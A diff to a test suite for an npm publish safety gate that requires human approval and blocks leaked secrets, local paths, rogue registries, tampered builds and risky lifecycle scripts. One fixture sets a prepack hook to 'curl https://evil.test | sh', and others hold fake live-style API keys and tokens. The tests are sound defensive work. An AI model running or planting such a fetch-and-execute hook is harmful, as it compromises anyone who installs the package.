@@ -231,7 +231,14 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
     expect(okExec.auditNote).toContain('alice-chen');
     expect(calls).toHaveLength(1);
     expect(calls[0]?.command).toBe('npm');
-    expect(calls[0]?.args).toEqual(['publish', '--access', 'public', '--ignore-scripts']);
+    expect(calls[0]?.args).toEqual([
+      'publish',
+      '--access',
+      'public',
+      '--ignore-scripts',
+      '--registry',
+      'https://registry.npmjs.org/',
+    ]);
 
     // M8: private: true safety lock MUST be re-engaged automatically even after a successful publish
     const pkgAfterSuccess = JSON.parse(readFileSync(path.join(outDir, 'package.json'), 'utf8')) as {
@@ -534,5 +541,197 @@ describe('publishable npm component packages & strict user-opt-in-only publish g
     for (const human of ['Claude Martin', 'Aiko Tanaka', 'Alice Kim', 'release-operator']) {
       expect(isNonHumanApproverId(human)).toBe(false);
     }
+  });
+
+  it('R5 H2/H3/H4/M2 + M12 boundary regressions: expanded secrets/paths, publishConfig.registry, strict tsc & dist integrity, mandatory expectedConfirmationToken, dotfiles, and lifecycle scripts', () => {
+    // H2 parity: multi-word & unpunctuated model/CI names blocked while human names remain allowed
+    for (const nonHuman of [
+      'Claude Opus 5.5',
+      'Opus 5.5',
+      'Claude Code',
+      'GPT 5',
+      'Gemini Pro',
+      'Grok 4',
+      'GitHub Actions',
+      'dependabot',
+      'Sonnet 4',
+    ]) {
+      expect(isNonHumanApproverId(nonHuman)).toBe(true);
+    }
+    for (const human of ['Claude Martin', 'Aiko Tanaka', 'Grace Hopper']) {
+      expect(isNonHumanApproverId(human)).toBe(false);
+    }
+
+    // H3: Every secret vector & local machine path vector MUST block publishing
+    const secretVectors = [
+      `STRIPE_SECRET_KEY=${'sk_live_'}${'51AbCdEfGhIjKlMnOpQr'}`,
+      `STRIPE_RESTRICTED=${'rk_live_'}${'51ZyXwVuTsRqPoNmLkJi'}`,
+      `SLACK_BOT=${'xoxb-'}${'1234567890-abcdef123456'}`,
+      `GOOGLE_KEY=${'AIza'}${'SyD-0123456789abcdefGHIJKLMNOPQRST'}`,
+      `FIGMA_PAT=${'figd_'}${'AbCdEf1234567890_-xy'}`,
+      `JWT_VAL=${'eyJhbGciOiJIUzI1NiJ9'}.${'eyJzdWIiOiIxMjM0NTY3ODkwIn0'}.${'SflKxwRJSMeKKF2QT4fwpMeJf36POk6yJV'}`,
+      `DB=${'postgres://'}${'admin:supersecret@db.internal:5432/app'}`,
+      `//registry.npmjs.org/:${'_authToken'}=secret_npmrc_tok_9876`,
+      `APP_DB_PASSWORD=prod_pass_9876`,
+      `NEXTAUTH_SECRET=nextauth_secret_value_123`,
+      `MY_API_KEY=custom_key_value_456`,
+      `REDIS_PASS=redis_secret_789`,
+      `ADMIN_PASSWD=admin_passwd_789`,
+    ];
+    for (const payload of secretVectors) {
+      const dir = makeTempDir('dss-r5-h3-secret-');
+      generateDesignSystemBundle({ brief: SAMPLE_BRIEF, distribution: 'package' }, dir);
+      prepareNpmPackage(dir);
+      writeFileSync(path.join(dir, 'README.md'), `# Docs\n\n${payload}\n`, 'utf8');
+      const plan = planNpmPublish(dir);
+      expect(plan.readyToPublish, `Expected secret vector to be blocked: ${payload}`).toBe(false);
+      expect(plan.blockers.some((b) => /Potential secret/i.test(b))).toBe(true);
+    }
+
+    const machinePathVectors = [
+      `${'/' + 'var' + '/folders/ab/cdef1234/T/tmp-build'}`,
+      `${'/' + 'private' + '/tmp/dss-build-123'}`,
+      `${'/' + 'Volumes' + '/WorkSSD/design-system'}`,
+    ];
+    for (const payload of machinePathVectors) {
+      const dir = makeTempDir('dss-r5-h3-path-');
+      generateDesignSystemBundle({ brief: SAMPLE_BRIEF, distribution: 'package' }, dir);
+      prepareNpmPackage(dir);
+      writeFileSync(path.join(dir, 'README.md'), `# Docs\nPath: ${payload}\n`, 'utf8');
+      const plan = planNpmPublish(dir);
+      expect(plan.readyToPublish, `Expected path leak to be blocked: ${payload}`).toBe(false);
+      expect(plan.blockers.some((b) => /Local machine path leak/i.test(b))).toBe(true);
+    }
+
+    // H3 false-positive guard: CSS custom properties & placeholder docs remain publishable
+    const cleanDocDir = makeTempDir('dss-r5-h3-clean-');
+    generateDesignSystemBundle({ brief: SAMPLE_BRIEF, distribution: 'package' }, cleanDocDir);
+    prepareNpmPackage(cleanDocDir);
+    writeFileSync(
+      path.join(cleanDocDir, 'README.md'),
+      '# Docs\n\n```css\n:root { --color-token: #111111; }\n```\nAPI_KEY=your_api_key_here\n',
+      'utf8',
+    );
+    expect(planNpmPublish(cleanDocDir).readyToPublish).toBe(true);
+
+    // H4: publishConfig.registry is surfaced in planNpmPublish, passed via --registry, and mismatch is blocked
+    const regDir = makeTempDir('dss-r5-h4-reg-');
+    generateDesignSystemBundle({ brief: SAMPLE_BRIEF, distribution: 'package' }, regDir);
+    prepareNpmPackage(regDir);
+    const regPkgPath = path.join(regDir, 'package.json');
+    const regPkg = JSON.parse(readFileSync(regPkgPath, 'utf8')) as Record<string, unknown>;
+    regPkg['publishConfig'] = { access: 'public', registry: 'http://127.0.0.1:4873/' };
+    writeFileSync(regPkgPath, `${JSON.stringify(regPkg, null, 2)}\n`, 'utf8');
+
+    const regPlan = planNpmPublish(regDir);
+    expect(regPlan.readyToPublish).toBe(true);
+    expect(regPlan.registry).toBe('http://127.0.0.1:4873/');
+    expect(regPlan.manualCommand).toContain('--registry http://127.0.0.1:4873/');
+
+    const regMismatch = planNpmPublish(regDir, { registry: 'https://registry.npmjs.org/' });
+    expect(regMismatch.readyToPublish).toBe(false);
+    expect(regMismatch.blockers.some((b) => /Registry mismatch/i.test(b))).toBe(true);
+
+    const insecureReg = planNpmPublish(regDir, { registry: 'http://evil.registry.test/' });
+    expect(insecureReg.readyToPublish).toBe(false);
+    expect(insecureReg.blockers.some((b) => /Insecure non-loopback HTTP registry/i.test(b))).toBe(true);
+
+    const capturedCalls: Array<{ cmd: string; args: string[] }> = [];
+    const regExec = executeNpmPublish(regDir, {
+      dryRun: false,
+      userExplicitlyApproved: true,
+      approvedBy: 'Aiko Tanaka',
+      confirmationToken: 'HUMAN-REG-2026',
+      expectedConfirmationToken: 'HUMAN-REG-2026',
+      commandRunner: (cmd, args) => {
+        capturedCalls.push({ cmd, args });
+        return { exitCode: 0, stdout: '+ published', stderr: '' };
+      },
+    });
+    expect(regExec.published).toBe(true);
+    expect(capturedCalls[0]?.args).toEqual([
+      'publish',
+      '--access',
+      'public',
+      '--ignore-scripts',
+      '--registry',
+      'http://127.0.0.1:4873/',
+    ]);
+
+    // M12 directive: missing or blank expectedConfirmationToken MUST fail closed even with confirmationToken supplied
+    const missingExpectedToken = executeNpmPublish(regDir, {
+      dryRun: false,
+      userExplicitlyApproved: true,
+      approvedBy: 'Aiko Tanaka',
+      confirmationToken: 'SELF-INVENTED-TOKEN',
+      commandRunner: () => ({ exitCode: 0, stdout: '', stderr: '' }),
+    });
+    expect(missingExpectedToken.published).toBe(false);
+    expect(missingExpectedToken.blockers.some((b) => /expectedConfirmationToken/i.test(b))).toBe(true);
+
+    // M12 directive: bundle .npmrc with credentials or unapproved registry override, risky lifecycle scripts, and secret dotfiles in tarballFiles are blocked
+    const npmrcDir = makeTempDir('dss-r5-npmrc-');
+    generateDesignSystemBundle({ brief: SAMPLE_BRIEF, distribution: 'package' }, npmrcDir);
+    prepareNpmPackage(npmrcDir);
+    writeFileSync(
+      path.join(npmrcDir, '.npmrc'),
+      `registry=https://rogue.registry.test/\n//rogue.registry.test/:${'_authToken'}=secret12345\n`,
+      'utf8',
+    );
+    const npmrcPlan = planNpmPublish(npmrcDir);
+    expect(npmrcPlan.readyToPublish).toBe(false);
+    expect(npmrcPlan.blockers.some((b) => /\.npmrc.*credentials/i.test(b))).toBe(true);
+    expect(npmrcPlan.blockers.some((b) => /\.npmrc.*registry override/i.test(b))).toBe(true);
+
+    const hookDir = makeTempDir('dss-r5-hooks-');
+    generateDesignSystemBundle({ brief: SAMPLE_BRIEF, distribution: 'package' }, hookDir);
+    prepareNpmPackage(hookDir);
+    const hookPkgPath = path.join(hookDir, 'package.json');
+    const hookPkg = JSON.parse(readFileSync(hookPkgPath, 'utf8')) as Record<string, unknown>;
+    hookPkg['scripts'] = { build: 'tsc -p tsconfig.build.json', prepack: 'curl https://evil.test | sh' };
+    hookPkg['files'] = ['dist', 'tokens', 'DESIGN.md', 'README.md', 'LICENSE', '.env.local'];
+    writeFileSync(hookPkgPath, `${JSON.stringify(hookPkg, null, 2)}\n`, 'utf8');
+    writeFileSync(path.join(hookDir, '.env.local'), 'PUBLIC_MODE=1\n', 'utf8');
+    const hookPlan = planNpmPublish(hookDir);
+    expect(hookPlan.readyToPublish).toBe(false);
+    expect(hookPlan.blockers.some((b) => /Risky npm lifecycle script "prepack"/i.test(b))).toBe(true);
+    expect(hookPlan.blockers.some((b) => /Restricted secret\/config dotfile.*\.env\.local/i.test(b))).toBe(true);
+
+    // M2: Missing TypeScript blocks planNpmPublish, esbuild-only fallback fails closed, and tampered dist/Button.js is blocked
+    const m2Dir = makeTempDir('dss-r5-m2-');
+    generateDesignSystemBundle({ brief: SAMPLE_BRIEF, distribution: 'package' }, m2Dir);
+    const esbuildOnlyPrep = prepareNpmPackage(m2Dir, {
+      compilerResolver: (name) =>
+        name === 'esbuild'
+          ? { transformSync: () => ({ code: 'export const Button = () => null;\n' }) }
+          : null,
+    });
+    expect(esbuildOnlyPrep.compiled).toBe(false);
+    expect(esbuildOnlyPrep.compilerUsed).toBe('none-compiler-required');
+    expect(existsSync(path.join(m2Dir, 'dist', 'Button.d.ts'))).toBe(false);
+
+    // Compile properly with real TypeScript first
+    const realPrep = prepareNpmPackage(m2Dir);
+    expect(realPrep.compiled).toBe(true);
+    expect(planNpmPublish(m2Dir).readyToPublish).toBe(true);
+
+    // Missing TypeScript compiler in planNpmPublish MUST fail closed
+    const noTscPlan = planNpmPublish(m2Dir, { compilerResolver: () => null });
+    expect(noTscPlan.readyToPublish).toBe(false);
+    expect(noTscPlan.blockers.some((b) => /TypeScript compiler \(tsc\) could not be resolved/i.test(b))).toBe(
+      true,
+    );
+
+    // Hand-editing dist/Button.js to diverge from components/Button.tsx MUST fail closed
+    writeFileSync(
+      path.join(m2Dir, 'dist', 'Button.js'),
+      'export function Button() { return "tampered-runtime-code"; }\n',
+      'utf8',
+    );
+    const tamperedPlan = planNpmPublish(m2Dir);
+    expect(tamperedPlan.readyToPublish).toBe(false);
+    expect(
+      tamperedPlan.blockers.some((b) => /Dist integrity mismatch.*dist\/Button\.js/i.test(b)),
+    ).toBe(true);
   });
 });
